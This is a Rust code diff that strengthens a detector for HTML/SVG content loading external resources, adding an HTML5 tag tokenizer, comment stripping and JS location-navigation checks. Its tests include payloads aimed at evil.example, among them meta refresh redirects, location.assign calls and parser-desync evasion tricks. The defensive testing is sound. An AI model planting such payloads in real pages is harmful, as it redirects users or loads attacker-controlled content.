@@ -506,42 +506,109 @@ pub(crate) fn read_regular_file_bounded(path: &Path, max_bytes: u64) -> Result<V
 pub(crate) const MAX_FIGURE_BYTES: u64 = 5 * 1024 * 1024;
 pub(crate) const MAX_WORKSPACE_TEXT_FILE_BYTES: u64 = 16 * 1024 * 1024;
 
-/// Find the byte offset of the closing `>` of an HTML/XML tag starting at `slice[0..]`, ignoring
-/// `>` characters inside single- or double-quoted attribute values.
+/// Find the byte offset of the closing `>` of an HTML/XML tag starting at `slice[0..]`, following
+/// HTML5 attribute tokenization (WHATWG HTML §13.2.5.32-38): distinguishes tag name,
+/// before-attribute-name (where `=` starts an attribute name rather than opening a quote),
+/// attribute name, after-attribute-name, before-attribute-value, unquoted value, and quoted value.
 pub(crate) fn find_html_tag_end(slice: &str) -> Option<usize> {
-    let bytes = slice.as_bytes();
-    let mut quote: Option<u8> = None;
-    for (i, &b) in bytes.iter().enumerate() {
-        if let Some(q) = quote {
-            if b == q {
-                quote = None;
+    #[derive(Clone, Copy)]
+    enum State {
+        TagName,
+        BeforeAttrName,
+        AttrName,
+        AfterAttrName,
+        BeforeAttrVal,
+        UnquotedVal,
+        Quoted(u8),
+    }
+    let mut state = State::TagName;
+    for (i, &b) in slice.as_bytes().iter().enumerate() {
+        match state {
+            State::TagName => match b {
+                b'>' => return Some(i),
+                b'/' => state = State::BeforeAttrName,
+                b if b.is_ascii_whitespace() => state = State::BeforeAttrName,
+                _ => {}
+            },
+            State::BeforeAttrName => match b {
+                b'>' => return Some(i),
+                b'/' => {}
+                b if b.is_ascii_whitespace() => {}
+                _ => state = State::AttrName,
+            },
+            State::AttrName => match b {
+                b'>' => return Some(i),
+                b'=' => state = State::BeforeAttrVal,
+                b'/' => state = State::BeforeAttrName,
+                b if b.is_ascii_whitespace() => state = State::AfterAttrName,
+                _ => {}
+            },
+            State::AfterAttrName => match b {
+                b'>' => return Some(i),
+                b'=' => state = State::BeforeAttrVal,
+                b'/' => state = State::BeforeAttrName,
+                b if b.is_ascii_whitespace() => {}
+                _ => state = State::AttrName,
+            },
+            State::BeforeAttrVal => match b {
+                b'>' => return Some(i),
+                b'"' | b'\'' => state = State::Quoted(b),
+                b if b.is_ascii_whitespace() => {}
+                _ => state = State::UnquotedVal,
+            },
+            State::UnquotedVal => match b {
+                b'>' => return Some(i),
+                b if b.is_ascii_whitespace() => state = State::BeforeAttrName,
+                _ => {}
+            },
+            State::Quoted(q) => {
+                if b == q {
+                    state = State::BeforeAttrName;
+                }
             }
-        } else if b == b'"' || b == b'\'' {
-            quote = Some(b);
-        } else if b == b'>' {
-            return Some(i);
         }
     }
     None
 }
 
+/// Locate the byte offset immediately past the end of an HTML comment whose `<!--` prefix has
+/// already been stripped, recognizing both `-->` and HTML5's `--!>` (plus abrupt `<!-->` / `<!--->`).
+fn find_html_comment_end(after_open: &str) -> usize {
+    if after_open.starts_with('>') {
+        return 1;
+    }
+    if after_open.starts_with("->") {
+        return 2;
+    }
+    let bytes = after_open.as_bytes();
+    let mut i = 0usize;
+    while i + 2 < bytes.len() {
+        if bytes[i] == b'-' && bytes[i + 1] == b'-' {
+            if bytes[i + 2] == b'>' {
+                return i + 3;
+            }
+            if bytes[i + 2] == b'!' && bytes.get(i + 3) == Some(&b'>') {
+                return i + 4;
+            }
+        }
+        i += 1;
+    }
+    after_open.len()
+}
+
 /// Scan `.html` (or `.svg` `<style>`) source for external `http(s)://`, `ws(s)://`, or
-/// protocol-relative `//` resource-loading constructs (`<script src=`, `<link href=`, `@import`,
-/// CSS `url(...)`, `fetch(`, `XMLHttpRequest`, `sendBeacon`, `WebSocket`, `EventSource`,
-/// `Worker`, `SharedWorker`, `importScripts`, dynamic `import(`, multi-line ES `import`/`export ... from`)
-/// across multi-line markup while ignoring literal prose URLs.
+/// protocol-relative `//` resource-loading constructs across markup, CSS, and JS while stripping
+/// HTML comments and JS comments inside `<script>` blocks and ignoring literal prose URLs.
 pub(crate) fn find_blocked_external_resource(html: &str) -> Option<(usize, String)> {
-    let low = html.to_ascii_lowercase();
-    if let Some(hit) = scan_html_tag_attr_url(html, &low, "<script", "src") {
+    if let Some(hit) = scan_html_tags_external(html) {
         return Some(hit);
     }
-    if let Some(hit) = scan_html_tag_attr_url(html, &low, "<link", "href") {
+    let scrubbed = strip_script_js_comments(html);
+    let low = scrubbed.to_ascii_lowercase();
+    if let Some(hit) = scan_keyword_external_url(&scrubbed, &low, "@import") {
         return Some(hit);
     }
-    if let Some(hit) = scan_keyword_external_url(html, &low, "@import") {
-        return Some(hit);
-    }
-    if let Some(hit) = scan_css_url_external(html, &low) {
+    if let Some(hit) = scan_css_url_external(&scrubbed, &low) {
         return Some(hit);
     }
     for kw in [
@@ -556,11 +623,500 @@ pub(crate) fn find_blocked_external_resource(html: &str) -> Option<(usize, Strin
         "importscripts(",
         "image-set(",
     ] {
-        if let Some(hit) = scan_call_external_url(html, &low, kw) {
+        if let Some(hit) = scan_call_external_url(&scrubbed, &low, kw) {
             return Some(hit);
         }
     }
-    scan_es_module_from_url(html, &low)
+    if let Some(hit) = scan_js_location_navigation(&scrubbed, &low) {
+        return Some(hit);
+    }
+    scan_es_module_from_url(&scrubbed, &low)
+}
+
+fn find_raw_close_tag(low: &str, from: usize, close_tag: &str) -> Option<usize> {
+    let mut pos = from;
+    while let Some(rel) = low[pos..].find(close_tag) {
+        let idx = pos + rel;
+        let after = idx + close_tag.len();
+        if low
+            .as_bytes()
+            .get(after)
+            .is_none_or(|b| b.is_ascii_whitespace() || matches!(b, b'>' | b'/'))
+        {
+            return Some(idx);
+        }
+        pos = after;
+    }
+    None
+}
+
+/// Replace `//...` and `/*...*/` JS comments inside `<script>...</script>` blocks with ASCII
+/// spaces while preserving string/template literals and `\n` bytes so line numbers stay exact.
+fn strip_script_js_comments(html: &str) -> String {
+    let low = html.to_ascii_lowercase();
+    let mut out = String::with_capacity(html.len());
+    let mut pos = 0usize;
+    while pos < html.len() {
+        let Some(rel) = html[pos..].find('<') else {
+            out.push_str(&html[pos..]);
+            break;
+        };
+        let lt = pos + rel;
+        out.push_str(&html[pos..lt]);
+        let rest_low = &low[lt..];
+        if rest_low.starts_with("<!--") {
+            let end = lt + 4 + find_html_comment_end(&html[lt + 4..]);
+            out.push_str(&html[lt..end]);
+            pos = end;
+            continue;
+        }
+        if rest_low.starts_with("<script")
+            && rest_low
+                .as_bytes()
+                .get(7)
+                .is_some_and(|b| b.is_ascii_whitespace() || matches!(b, b'>' | b'/'))
+            && let Some(gt_rel) = find_html_tag_end(&html[lt + 1..])
+        {
+            let body_start = lt + 1 + gt_rel + 1;
+            out.push_str(&html[lt..body_start]);
+            let body_end = find_raw_close_tag(&low, body_start, "</script").unwrap_or(html.len());
+            strip_js_comments_preserving_newlines(&html[body_start..body_end], &mut out);
+            pos = body_end;
+            continue;
+        }
+        out.push('<');
+        pos = lt + 1;
+    }
+    out
+}
+
+fn is_js_regex_prefix_keyword(ident: &str) -> bool {
+    matches!(
+        ident,
+        "return"
+            | "case"
+            | "throw"
+            | "in"
+            | "instanceof"
+            | "typeof"
+            | "void"
+            | "delete"
+            | "new"
+            | "do"
+            | "else"
+            | "yield"
+            | "await"
+            | "of"
+    )
+}
+
+fn copy_js_regex_literal(js: &str, start: usize, out: &mut String) -> usize {
+    let bytes = js.as_bytes();
+    out.push('/');
+    let mut i = start + 1;
+    let mut escaped = false;
+    let mut in_class = false;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if b == b'\n' || b == b'\r' {
+            break;
+        }
+        let ch = js[i..].chars().next().unwrap_or(' ');
+        out.push(ch);
+        i += ch.len_utf8();
+        if escaped {
+            escaped = false;
+            continue;
+        }
+        if b == b'\\' {
+            escaped = true;
+        } else if b == b'[' {
+            in_class = true;
+        } else if b == b']' && in_class {
+            in_class = false;
+        } else if b == b'/' && !in_class {
+            break;
+        }
+    }
+    i
+}
+
+fn strip_js_comments_preserving_newlines(js: &str, out: &mut String) {
+    let bytes = js.as_bytes();
+    let mut i = 0usize;
+    let mut quote: Option<u8> = None;
+    let mut escaped = false;
+    let mut regex_allowed = true;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if let Some(q) = quote {
+            let ch = js[i..].chars().next().unwrap_or(' ');
+            out.push(ch);
+            if escaped {
+                escaped = false;
+            } else if b == b'\\' {
+                escaped = true;
+            } else if b == q {
+                quote = None;
+                regex_allowed = false;
+            }
+            i += ch.len_utf8();
+            continue;
+        }
+        if matches!(b, b'"' | b'\'' | b'`') {
+            quote = Some(b);
+            out.push(b as char);
+            i += 1;
+            continue;
+        }
+        if b == b'/' && bytes.get(i + 1) == Some(&b'/') {
+            while i < bytes.len() && bytes[i] != b'\n' {
+                out.push(' ');
+                i += 1;
+            }
+            continue;
+        }
+        if b == b'/' && bytes.get(i + 1) == Some(&b'*') {
+            out.push_str("  ");
+            i += 2;
+            while i < bytes.len() {
+                if bytes[i] == b'*' && bytes.get(i + 1) == Some(&b'/') {
+                    out.push_str("  ");
+                    i += 2;
+                    break;
+                }
+                if bytes[i] == b'\n' {
+                    out.push('\n');
+                    i += 1;
+                } else {
+                    let ch_len = js[i..].chars().next().map_or(1, char::len_utf8);
+                    out.push(' ');
+                    i += ch_len;
+                }
+            }
+            continue;
+        }
+        if b == b'/' && regex_allowed {
+            i = copy_js_regex_literal(js, i, out);
+            regex_allowed = false;
+            continue;
+        }
+        if b.is_ascii_alphabetic() || b == b'_' || b == b'$' {
+            let start = i;
+            while i < bytes.len()
+                && (bytes[i].is_ascii_alphanumeric() || bytes[i] == b'_' || bytes[i] == b'$')
+            {
+                i += 1;
+            }
+            let ident = &js[start..i];
+            out.push_str(ident);
+            regex_allowed = is_js_regex_prefix_keyword(ident);
+            continue;
+        }
+        if b.is_ascii_digit() {
+            out.push(b as char);
+            regex_allowed = false;
+            i += 1;
+            continue;
+        }
+        if !b.is_ascii_whitespace() {
+            regex_allowed = !matches!(b, b')' | b']');
+        }
+        let ch = js[i..].chars().next().unwrap_or(' ');
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+}
+
+fn scan_srcset_external(val: &str) -> Option<String> {
+    for token in val.split_ascii_whitespace() {
+        let trimmed = token.trim_matches(',');
+        if is_blocked_external_url(trimmed) {
+            return Some(trimmed.to_string());
+        }
+        if token.contains(',') {
+            for part in token.split(',') {
+                let p = part.trim();
+                if is_blocked_external_url(p) {
+                    return Some(p.to_string());
+                }
+            }
+        }
+    }
+    None
+}
+
+fn scan_meta_refresh_external(content: &str) -> Option<String> {
+    let sep = content.find([';', ','])?;
+    let mut rest = content[sep + 1..].trim_start();
+    if rest.len() >= 3 && rest[..3].eq_ignore_ascii_case("url") {
+        let after_url = rest[3..].trim_start();
+        if let Some(after_eq) = after_url.strip_prefix('=') {
+            rest = after_eq.trim_start();
+        }
+    }
+    let val = read_attr_or_quoted_value(rest)?;
+    is_blocked_external_url(val).then(|| val.trim().to_string())
+}
+
+fn parse_html_tag_attrs(tag_body: &str) -> Vec<(String, String)> {
+    let bytes = tag_body.as_bytes();
+    let mut i = 0usize;
+    let mut out = Vec::new();
+    while i < bytes.len() {
+        while i < bytes.len() && (bytes[i].is_ascii_whitespace() || bytes[i] == b'/') {
+            i += 1;
+        }
+        if i >= bytes.len() {
+            break;
+        }
+        let name_start = i;
+        while i < bytes.len()
+            && !bytes[i].is_ascii_whitespace()
+            && bytes[i] != b'='
+            && bytes[i] != b'/'
+        {
+            i += 1;
+        }
+        let name_low = tag_body[name_start..i].to_ascii_lowercase();
+        while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+            i += 1;
+        }
+        if i < bytes.len() && bytes[i] == b'=' {
+            i += 1;
+            while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+                i += 1;
+            }
+            let val = if i < bytes.len() && matches!(bytes[i], b'"' | b'\'') {
+                let q = bytes[i];
+                i += 1;
+                let vs = i;
+                while i < bytes.len() && bytes[i] != q {
+                    i += 1;
+                }
+                let s = &tag_body[vs..i];
+                if i < bytes.len() {
+                    i += 1;
+                }
+                s
+            } else {
+                let vs = i;
+                while i < bytes.len() && !bytes[i].is_ascii_whitespace() {
+                    i += 1;
+                }
+                &tag_body[vs..i]
+            };
+            out.push((name_low, val.to_string()));
+        }
+    }
+    out
+}
+
+fn check_html_tag_external(tag_low: &str, tag_body: &str) -> Option<String> {
+    let is_target = matches!(
+        tag_low,
+        "script"
+            | "link"
+            | "img"
+            | "iframe"
+            | "image"
+            | "audio"
+            | "video"
+            | "source"
+            | "object"
+            | "embed"
+            | "meta"
+    );
+    if !is_target {
+        return None;
+    }
+    let attrs = parse_html_tag_attrs(tag_body);
+    if tag_low == "meta" {
+        let is_refresh = attrs
+            .iter()
+            .any(|(k, v)| k == "http-equiv" && v.trim().eq_ignore_ascii_case("refresh"));
+        if is_refresh {
+            for (k, v) in &attrs {
+                if k == "content"
+                    && let Some(u) = scan_meta_refresh_external(v)
+                {
+                    return Some(u);
+                }
+            }
+        }
+        return None;
+    }
+    for (k, v) in &attrs {
+        let check_single = match tag_low {
+            "script" | "iframe" | "audio" | "embed" => k == "src",
+            "link" => k == "href",
+            "img" | "source" => k == "src",
+            "video" => k == "src" || k == "poster",
+            "object" => k == "data",
+            "image" => k == "href" || k == "xlink:href",
+            _ => false,
+        };
+        if check_single && is_blocked_external_url(v) {
+            return Some(v.trim().to_string());
+        }
+        if matches!(tag_low, "img" | "source")
+            && k == "srcset"
+            && let Some(u) = scan_srcset_external(v)
+        {
+            return Some(u);
+        }
+    }
+    None
+}
+
+fn scan_html_tags_external(html: &str) -> Option<(usize, String)> {
+    let low = html.to_ascii_lowercase();
+    let mut pos = 0usize;
+    while pos < html.len() {
+        let Some(rel) = html[pos..].find('<') else {
+            break;
+        };
+        let lt = pos + rel;
+        let rest = &html[lt + 1..];
+        if let Some(after_open) = rest.strip_prefix("!--") {
+            pos = lt + 4 + find_html_comment_end(after_open);
+            continue;
+        }
+        let Some(first_b) = rest.as_bytes().first().copied() else {
+            break;
+        };
+        if !first_b.is_ascii_alphabetic() {
+            pos = lt + 1;
+            continue;
+        }
+        let Some(gt_rel) = find_html_tag_end(rest) else {
+            pos = lt + 1;
+            continue;
+        };
+        let tag_inner = &rest[..gt_rel];
+        let name_end = tag_inner
+            .find(|c: char| c.is_ascii_whitespace() || c == '/')
+            .unwrap_or(tag_inner.len());
+        let tag_low = tag_inner[..name_end].to_ascii_lowercase();
+        let tag_body = &tag_inner[name_end..];
+        if let Some(url) = check_html_tag_external(&tag_low, tag_body) {
+            return Some((line_number_at(html, lt), url));
+        }
+        let after_gt = lt + 1 + gt_rel + 1;
+        if tag_low == "script" {
+            pos = find_raw_close_tag(&low, after_gt, "</script").unwrap_or(html.len());
+        } else if tag_low == "style" {
+            pos = find_raw_close_tag(&low, after_gt, "</style").unwrap_or(html.len());
+        } else {
+            pos = after_gt;
+        }
+    }
+    None
+}
+
+fn scan_js_location_navigation(js: &str, low: &str) -> Option<(usize, String)> {
+    let mut pos = 0usize;
+    while let Some(rel) = low[pos..].find("location") {
+        let start = pos + rel;
+        let after = start + "location".len();
+        let prev_ok = start == 0
+            || !(low.as_bytes()[start - 1].is_ascii_alphanumeric()
+                || matches!(low.as_bytes()[start - 1], b'_' | b'$'));
+        let next_ok = low
+            .as_bytes()
+            .get(after)
+            .is_none_or(|b| !(b.is_ascii_alphanumeric() || matches!(b, b'_' | b'$')));
+        pos = after;
+        if !(prev_ok && next_ok) {
+            continue;
+        }
+        let tail_orig = &js[after..];
+        let tail_low = &low[after..];
+        let ws = tail_low.len() - tail_low.trim_start().len();
+        let rest_orig = &tail_orig[ws..];
+        let rest_low = &tail_low[ws..];
+
+        // Case 1: `location = "https://..."`
+        if let Some(after_eq) = rest_orig.strip_prefix('=')
+            && !after_eq.starts_with('=')
+            && let Some(val) = read_attr_or_quoted_value(after_eq)
+            && is_blocked_external_url(val)
+        {
+            return Some((line_number_at(js, start), val.trim().to_string()));
+        }
+        // Case 2: `location.href = "..."`, `location.assign("...")`, `location.replace("...")`
+        if let Some(after_dot_low) = rest_low.strip_prefix('.') {
+            let dot_ws = after_dot_low.len() - after_dot_low.trim_start().len();
+            let prop_low = &after_dot_low[dot_ws..];
+            let prop_orig = &rest_orig[1 + dot_ws..];
+            if let Some(url) = match_location_prop_nav(prop_orig, prop_low) {
+                return Some((line_number_at(js, start), url));
+            }
+        }
+        // Case 3: `location["href"] = "..."` / `location['href'] = "..."`
+        if let Some(after_br_low) = rest_low.strip_prefix('[') {
+            let br_trim = after_br_low.trim_start();
+            let br_off = rest_low.len() - br_trim.len();
+            let prop_hit = br_trim
+                .strip_prefix("\"href\"")
+                .or_else(|| br_trim.strip_prefix("'href'"));
+            if let Some(after_key) = prop_hit
+                && let Some(after_close) = after_key.trim_start().strip_prefix(']')
+            {
+                let consumed = br_off + (br_trim.len() - after_close.len());
+                let after_close_orig = rest_orig[consumed..].trim_start();
+                if let Some(after_eq) = after_close_orig.strip_prefix('=')
+                    && !after_eq.starts_with('=')
+                    && let Some(val) = read_attr_or_quoted_value(after_eq)
+                    && is_blocked_external_url(val)
+                {
+                    return Some((line_number_at(js, start), val.trim().to_string()));
+                }
+            }
+        }
+    }
+    None
+}
+
+fn match_location_prop_nav(prop_orig: &str, prop_low: &str) -> Option<String> {
+    if let Some(after_href) = prop_low.strip_prefix("href")
+        && after_href
+            .as_bytes()
+            .first()
+            .is_none_or(|b| !(b.is_ascii_alphanumeric() || matches!(b, b'_' | b'$')))
+    {
+        let tail = prop_orig[4..].trim_start();
+        if let Some(after_eq) = tail.strip_prefix('=')
+            && !after_eq.starts_with('=')
+            && let Some(val) = read_attr_or_quoted_value(after_eq)
+            && is_blocked_external_url(val)
+        {
+            return Some(val.trim().to_string());
+        }
+    }
+    for meth in ["assign", "replace"] {
+        if let Some(after_m) = prop_low.strip_prefix(meth) {
+            let trimmed_low = after_m.trim_start();
+            if trimmed_low.starts_with('(') {
+                let paren_off = meth.len() + (after_m.len() - trimmed_low.len()) + 1;
+                let mut window_end = (paren_off + 240).min(prop_orig.len());
+                while window_end > paren_off && !prop_orig.is_char_boundary(window_end) {
+                    window_end -= 1;
+                }
+                let slice = &prop_orig[paren_off..window_end];
+                let upto_close = slice.split(')').next().unwrap_or(slice);
+                for (i, ch) in upto_close.char_indices() {
+                    if matches!(ch, '"' | '\'' | '`')
+                        && let Some(val) = read_attr_or_quoted_value(&upto_close[i..])
+                        && is_blocked_external_url(val)
+                    {
+                        return Some(val.trim().to_string());
+                    }
+                }
+            }
+        }
+    }
+    None
 }
 
 fn line_number_at(s: &str, byte_idx: usize) -> usize {
@@ -623,43 +1179,6 @@ fn read_attr_or_quoted_value(s: &str) -> Option<&str> {
             .unwrap_or(t.len());
         Some(&t[..end])
     }
-}
-
-fn scan_html_tag_attr_url(html: &str, low: &str, tag: &str, attr: &str) -> Option<(usize, String)> {
-    let mut pos = 0usize;
-    while let Some(rel) = low[pos..].find(tag) {
-        let start = pos + rel;
-        let after_tag = start + tag.len();
-        let next_b = low.as_bytes().get(after_tag).copied().unwrap_or(b' ');
-        pos = after_tag;
-        if !(next_b.is_ascii_whitespace() || next_b == b'>' || next_b == b'/') {
-            continue;
-        }
-        let Some(gt_rel) = find_html_tag_end(&low[after_tag..]) else {
-            break;
-        };
-        let tag_end = after_tag + gt_rel;
-        let tag_low = &low[after_tag..tag_end];
-        let tag_orig = &html[after_tag..tag_end];
-        let mut ap = 0usize;
-        while let Some(ar) = tag_low[ap..].find(attr) {
-            let a_idx = ap + ar;
-            let prev_ok = a_idx == 0
-                || tag_low.as_bytes()[a_idx - 1].is_ascii_whitespace()
-                || matches!(tag_low.as_bytes()[a_idx - 1], b'/' | b'"' | b'\'');
-            let after_attr = tag_orig[a_idx + attr.len()..].trim_start();
-            ap = a_idx + attr.len();
-            if prev_ok
-                && let Some(after_eq) = after_attr.strip_prefix('=')
-                && let Some(val) = read_attr_or_quoted_value(after_eq)
-                && is_blocked_external_url(val)
-            {
-                return Some((line_number_at(html, start), val.trim().to_string()));
-            }
-        }
-        pos = tag_end + 1;
-    }
-    None
 }
 
 fn scan_keyword_external_url(html: &str, low: &str, kw: &str) -> Option<(usize, String)> {
@@ -1481,7 +2000,7 @@ pub fn is_valid_default_key(s: &str) -> bool {
 pub fn validate_no_control_bytes(s: &str, field: &str) -> std::result::Result<(), String> {
     if let Some(ctrl) = s
         .bytes()
-        .find(|&c| c < 0x20 && !matches!(c, b'\n' | b'\r' | b'\t'))
+        .find(|&c| (c < 0x20 && !matches!(c, b'\n' | b'\r' | b'\t')) || c == 0x7f)
     {
         return Err(format!("{field} contains ASCII control byte 0x{ctrl:02x}"));
     }
@@ -2735,6 +3254,90 @@ mod tests {
             ),
             None
         );
+
+        // JS comments inside `<script>` must not false-positive, and HTML5 unquoted quotes must
+        // not swallow following tags; expanded HTML media/meta tags and JS location nav are caught.
+        assert_eq!(
+            find_blocked_external_resource(
+                "<script>\n// fetch(\"https://cdn.example/commented.js\")\n/* window.location = \"https://evil.example\" */\nconst s = \"x\".replace(\"https://arxiv.org/\", \"\");\nif (location.href === \"https://example.com\") {}\n</script>\n<!-- <img src=\"https://cdn.example/comment.png\"> -->\n<img alt='src=\"https://example.com\"' src=\"data:image/png;base64,AA==\">"
+            ),
+            None
+        );
+        for (label, payload) in [
+            (
+                "unquoted attr quote desync",
+                r#"<div a=x"b><script src="https://evil.example/desync.js"></script>"#,
+            ),
+            ("img src", r#"<img src="https://evil.example/a.png">"#),
+            (
+                "img srcset",
+                r#"<img srcset="local.png 1x, https://evil.example/hi.png 2x">"#,
+            ),
+            (
+                "iframe src",
+                r#"<iframe src="https://evil.example/f"></iframe>"#,
+            ),
+            (
+                "svg image xlink",
+                r#"<svg><image xlink:href="https://evil.example/i.png"/></svg>"#,
+            ),
+            (
+                "video poster",
+                r#"<video poster="https://evil.example/p.jpg"></video>"#,
+            ),
+            (
+                "object data",
+                r#"<object data="https://evil.example/o.swf"></object>"#,
+            ),
+            ("embed src", r#"<embed src="https://evil.example/e.pdf">"#),
+            (
+                "meta refresh",
+                r#"<meta http-equiv="refresh" content="0; url=https://evil.example/r">"#,
+            ),
+            (
+                "location assign",
+                r#"<script>window.location.assign("https://evil.example/go")</script>"#,
+            ),
+            (
+                "location replace",
+                r#"<script>location.replace("https://evil.example/rep")</script>"#,
+            ),
+            (
+                "location href set",
+                r#"<script>document.location.href = "https://evil.example/h"</script>"#,
+            ),
+            (
+                "location bare set",
+                r#"<script>window.location = 'https://evil.example/b'</script>"#,
+            ),
+            (
+                "html5 leading-equals attr quote desync",
+                r#"<div ="><meta http-equiv="refresh" content="0;url=https://evil.example">"#,
+            ),
+            (
+                "html5 bang-closed comment",
+                r#"<!-- --!><meta http-equiv="refresh" content="0;url=https://evil.example">"#,
+            ),
+            (
+                "js regex class slash-star",
+                r#"<script>const r = /[/*]/; location.href = "https://evil.example";</script>"#,
+            ),
+            (
+                "js regex escaped double-slash",
+                r#"<script>var r = /\/\//; location = "https://evil.example";</script>"#,
+            ),
+        ] {
+            assert!(
+                find_blocked_external_resource(payload).is_some(),
+                "must detect external resource for `{label}`"
+            );
+        }
+        // Line numbers remain exact after multi-line JS block comment stripping.
+        let hit_after_comment = find_blocked_external_resource(
+            "<script>\n/*\nline3\nline4\n*/\nlocation.href = \"https://evil.example/l6\";\n</script>",
+        )
+        .expect("must detect line 6 location.href");
+        assert_eq!(hit_after_comment.0, 6);
     }
 
     #[test]
